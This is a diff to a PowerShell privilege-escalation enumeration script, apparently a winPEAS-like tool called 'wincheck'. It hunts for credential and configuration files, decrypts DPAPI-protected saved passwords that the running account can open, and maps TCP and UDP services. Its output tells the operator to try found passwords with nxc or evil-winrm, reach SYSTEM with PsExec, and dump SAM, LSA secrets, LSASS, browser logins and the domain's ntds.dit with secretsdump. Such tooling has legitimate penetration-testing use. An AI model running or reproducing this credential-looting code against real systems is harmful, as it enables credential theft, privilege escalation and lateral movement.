 $files = @(); if ($script:UFiles.Count) { $files = @(@(@($script:UFiles -match '(?i)\.(ps1|psm1|bat|cmd|vbs|txt|xml|clixml|ini|config|conf|cfg|cnf|json|ya?ml|properties|php|asp|aspx|ashx|cs|vb|py|sh|sql|inf|env|reg|kix|pl)$|\\\.env$') -notmatch $PRUNE) -notmatch ('(?i)^' + [regex]::Escape($Root) + 'Users\\[^\\]+\\AppData\\(Local|LocalLow)\\|\.min\.js$')) }
 if ($files.Count -gt 20000) { $files = $files[0..19999] }
 $files = @($files | Sort-Object { $_.Split('\').Count })
@@ -1954,6 +2631,11 @@ foreach ($p in $files) {
     if ($pw) { Hi 'SecureString file' "${p}: a saved credential (SecureString under DPAPI) that this account opens: $(if ($pu) { "user $pu, " })password $pw" }
     elseif (-not $Full) { Mid "${p}:$($dp[0].LineNumber): a saved credential (SecureString under DPAPI), not opened from here: ConstrainedLanguage allows no call that opens it. It opens for the account that saved it, on this host. From a FullLanguage shell$(if ($script:PS2Eng) { ' (powershell -version 2 gives one here)' }): (Import-Clixml <file>).GetNetworkCredential().Password" }
     else { Mid "${p}:$($dp[0].LineNumber): a saved credential (SecureString under DPAPI) that this account cannot open: it opens for the account that saved it, on this host. As that account: (Import-Clixml <file>).GetNetworkCredential().Password, or for a bare hex line (New-Object Management.Automation.PSCredential 'x', (Get-Content <file> | ConvertTo-SecureString)).GetNetworkCredential().Password" }
+  }
+  $db = @($found | Where-Object { $_.Line -cmatch $DPB64 } | Select-Object -First 1)
+  if ($db.Count -and -not $script:Looted.ContainsKey($p.ToLower())) {
+    $lo = @(LootFile $p (Owner $p))
+    if ($lo.Count) { $lo } elseif (-not $Full) { Mid "${p}:$($db[0].LineNumber): a value under DPAPI (base64), not opened: ConstrainedLanguage allows no call that opens it. From a FullLanguage shell as the account that saved it wincheck prints it" }
   }
   $an = AdmNear $p $hits
   if ($an) { Hi 'Password next to an admin account' "password next to the local admin account $($an[0]) in ${p}:$($an[1]): try it, nxc smb <this host> -u $($an[0]) -p '<password>' --local-auth (Pwn3d! = admin), or RDP / evil-winrm with it" }
@@ -2099,9 +2781,12 @@ foreach ($r in $roots) {
 # listening TCP ports. A line whose remote end is 0.0.0.0:0 or [::]:0 listens, in every display language
 $PH = @{ '21' = 'FTP'; '22' = 'SSH'; '25' = 'SMTP'; '80' = 'HTTP'; '443' = 'HTTPS'; '1433' = 'MSSQL'; '1521' = 'Oracle'; '3306' = 'MySQL'; '5432' = 'PostgreSQL'; '5900' = 'VNC'; '6064' = 'Druva inSync'; '6379' = 'Redis'
   '53000' = 'ASUS DriverHub (ADU.exe)'; '8080' = 'HTTP'; '8443' = 'HTTPS (NSClient++ uses it)'; '8888' = 'CloudMe uses it'; '9401' = 'Veeam'; '14147' = 'FileZilla Server admin'; '17001' = '.NET remoting'; '27017' = 'MongoDB'; '4369' = 'Erlang port mapper'; '5466' = 'Wing FTP admin'; '8000' = 'HTTP'; '8089' = 'Splunk'; '9200' = 'Elasticsearch'; '2049' = 'NFS'; '11211' = 'memcached' }
-$lp = @{}; $lpo = @{}; $wide = @{}
+$lp = @{}; $lpo = @{}; $wide = @{}; $udp = @{}
+# a UDP service does not show in a TCP scan: the ones that are not Windows plumbing are named
+$UH = @{ '53' = 'DNS'; '69' = 'TFTP'; '111' = 'RPC port mapper'; '161' = 'SNMP'; '623' = 'IPMI'; '1434' = 'SQL Server browser'; '2049' = 'NFS'; '5060' = 'SIP' }
 foreach ($l in @(netstat.exe -ano 2>$null)) {
   $t = @("$l".Trim() -split '\s+')
+  if ($t.Count -eq 4 -and $t[0] -eq 'UDP' -and $t[1] -match '^(.+):(\d+)$' -and $matches[1] -notmatch '^(127\.|\[::1\]|\[fe80)') { $udp[$matches[2]] = "$($pn[$t[3]]) (pid $($t[3]))" }
   if ($t.Count -lt 5 -or $t[0] -ne 'TCP' -or $t[2] -notmatch '^(0\.0\.0\.0|\[::\]):0$') { continue }
   if ($t[1] -notmatch '^(.+):(\d+)$') { continue }
   $ad = $matches[1]; $po = $matches[2]; $who = "$($pn[$t[4]]) (pid $($t[4])$(if ($own[$t[4]] -and $own[$t[4]] -ne 'N/A') { ", $($own[$t[4]])" }))"
@@ -2152,6 +2837,13 @@ foreach ($po in @($wide.Keys | Sort-Object { [int]$_ })) {
 }
 if ($ws.Count) { Inf "ports open to the network: $((Cap $ws 40) -join ', ')$(if ($nsys) { "  ($nsys Windows ports not listed)" }). A port your scan did not show is behind the firewall: forward it" }
 if ($wl.Count) { Det 'every listening port with its process:'; DInd $wl }
+$us = @(); $ul = @()
+foreach ($po in @($udp.Keys | Sort-Object { [int]$_ })) {
+  $ul += "$po $($udp[$po])$(if ($UH[$po]) { " [$($UH[$po])]" })"
+  if ($UH[$po] -or ([int]$po -lt 49152 -and $udp[$po] -notmatch '(?i)^(svchost|lsass|System|dns|\s*\()' -and $po -notmatch '^(123|137|138|500|1900|3702|4500|5050|5353|5355)$')) { $un = ''; if ($UH[$po]) { $un = " [$($UH[$po])]" } elseif ("$($udp[$po])" -match '^([^\s(]+)') { $un = " $($matches[1])" }; $us += "$po$un" }
+}
+if ($us.Count) { Inf "UDP services of this host (a TCP scan does not show them: nmap -sU -p <port> from Kali): $((Cap $us 15) -join ', ')" }
+if ($ul.Count) { Det 'every UDP port with its process:'; DInd $ul }
 
 # processes of other accounts
 $WINPROC = '(?i)^(System Idle Process|System|Registry|Secure System|Memory Compression|MemCompression|smss|csrss|wininit|winlogon|services|lsass|lsaiso|lsm|svchost|fontdrvhost|dwm|spoolsv|MsMpEng|NisSrv|MpDefenderCoreService|MpCmdRun|SecurityHealth\w+|Search\w+|sihost|taskhostw?|taskeng|ctfmon|explorer|RuntimeBroker|\w+ExperienceHost|TextInputHost|ApplicationFrameHost|SystemSettings\w*|dllhost|conhost|WmiPrvSE|WmiApSrv|WUDFHost|dasHost|audiodg|msdtc|VSSVC|sppsvc|SgrmBroker|LogonUI|userinit|unsecapp|TrustedInstaller|TiWorker|MoUsoCoreWorker|usocoreworker|CompPkgSrv|smartscreen|backgroundTaskHost|LockApp|wlms|vmtoolsd|vm3dservice|VGAuthService|vmacthlp|VBoxService|VBoxTray|rdpclip|wsmprovhost|winrshost|msedge\w*|MicrosoftEdge\w*|OneDrive\w*|Widgets?\w*|PhoneExperienceHost|UserOOBEBroker|AggregatorHost|uhssvc|dfsrs?|dfssvc|dns|ismserv|Microsoft\.ActiveDirectory\.WebServices|ntfrs|certsrv|inetinfo|w3wp|snmp|wermgr|WerFault|CExecSvc|sshd|ssh-agent|slui|mqsvc|vds|wbengine|msiexec|consent|osk|utilman|tabtip|TabTip32|PresentationFontCache|IntelCpHDCPSvc|igfx\w+|cmd|powershell|pwsh|tasklist|netstat|cloudbase-init|ec2\w*|amazon-ssm-agent|ssm-agent-worker|vmms|vmcompute|vmwp|NgcIso|CredentialEnrollmentManager|GameBar\w*|crashpad_handler|identity_helper|ShellHost|backgroundTransferHost|WindowsTerminal|OpenConsole|Taskmgr|mmc|ServerManager|LsaIso|WaaSMedicAgent|SystemSettingsBroker|DataExchangeHost|AppVShNotify|WinStore\.App|Microsoft\.\w+|MSASCuiL?|MSMQ|tzsync|wsqmcons|sdiagnhost|DeviceCensus|CompatTelRunner|MusNotif\w*|upfc|WMIADAP|WMIC|EoAExperiences|Narrator|atbroker|RdpSa\w*|tstheme|TSTheme|rdpinput|rdpshell|TabTip|ShellAppRuntime|FileCoAuth|SDXHelper|msteams\w*|ms-teams\w*)(\.exe)?$'
@@ -2875,7 +3567,8 @@ if ($Watch -gt 0) {
 
 Sec 'Summary'
 if ($AdminFull) { Inf "this shell is already $(if ($MySid -eq 'S-1-5-18') { 'SYSTEM' } else { 'admin (elevated)' }): no privesc is needed. Next: SYSTEM with PsExec64.exe -accepteula -s -i cmd, then loot SAM, LSA secrets, LSASS, DPAPI and the files of other users" }
-# what an admin or SYSTEM finds on this host, each with the line that reads it. Named and not dumped: the script reads no hash and no secret
+# what an admin or SYSTEM finds on this host, each with the line that reads it. Named and not dumped: the script reads no hash, no LSA secret
+# and no memory of LSASS (the saved passwords of the account it runs as are another matter: section 8 opens those)
 if ($AdminFull) {
   $hold = @('the hashes of the local accounts (SAM): nxc smb <this host> -u <admin> -p <password> --sam')
   $sa = @($script:SvcAcct | Select-Object -Unique)
@@ -2889,7 +3582,7 @@ if ($AdminFull) {
   $cm = @(Files @("$U\AppData\Local\Microsoft\Credentials\*", "$U\AppData\Roaming\Microsoft\Credentials\*") | ForEach-Object { Owner $_.FullName } | Where-Object { $_ } | Select-Object -Unique)
   if ($cm.Count) { $hold += "saved credentials (Credential Manager) of $((Cap $cm 8) -join ', '): in the --dpapi output" }
   $bl = @(Files @("$U\AppData\Local\Google\Chrome\User Data\*\Login Data", "$U\AppData\Local\Microsoft\Edge\User Data\*\Login Data", "$U\AppData\Roaming\Mozilla\Firefox\Profiles\*\logins.json") | ForEach-Object { Owner $_.FullName } | Where-Object { $_ } | Select-Object -Unique)
-  if ($bl.Count) { $hold += "saved browser logins of $((Cap $bl 8) -join ', '): in the --dpapi output (Chrome, Edge), or SharpChrome.exe logins / firefox_decrypt.py with the profile folder" }
+  if ($bl.Count) { $hold += "saved browser logins of $((Cap $bl 8) -join ', '): in the --dpapi output (Chrome, Edge); firefox_decrypt.py on Kali with a copy of the profile folder (Firefox)" }
   if ($script:IsDC) { $hold += "the domain database (ntds.dit), every hash of the domain: impacket-secretsdump -just-dc '<domain>/<admin>:<password>@<this host>'" }
   if (@($script:Shadow).Count) { $hold += "$(@($script:Shadow).Count) shadow copies with older SAM, SYSTEM and SECURITY hives (section 8)" }
   Inf 'this host holds, for an admin or SYSTEM (named here, not read by the script):'; Ind $hold
@@ -2900,6 +3593,8 @@ if ($script:HI.Count) { Inf "$($script:HI.Count) lines marked [VULN], in the ord
 elseif ($script:NR.Count) { Inf "no [VULN] line, but the result is not complete: $($script:NR.Count) sources were closed to this shell (below)" }
 else { Inf 'no [VULN] line' }
 if ($script:NR.Count) { Inf "not read in this shell, so no line above can rule these out:"; foreach ($r in $script:NR) { "       - $r" } }
+# every saved password that the account of this shell may open is printed in section 8. What stayed closed needs one more step, named here
+if ($script:ND.Count) { Inf "saved secrets that this run found and did not open, each with the one way that opens it:"; foreach ($r in $script:ND) { "       - $r" } }
 Inf "then: the $script:NM [+] lines above$(if ($script:NK) { ', then the [k] lines (last resort)' })$(if ($script:PeasPid) { ', then the winPEAS report' })"
 if ($script:Empty.Count) { Inf "nothing found in: $($script:Empty -join '; ')" }
 # a host whose clock is set back during the run (time sync after a revert) gives a negative difference: say so, print no wrong number
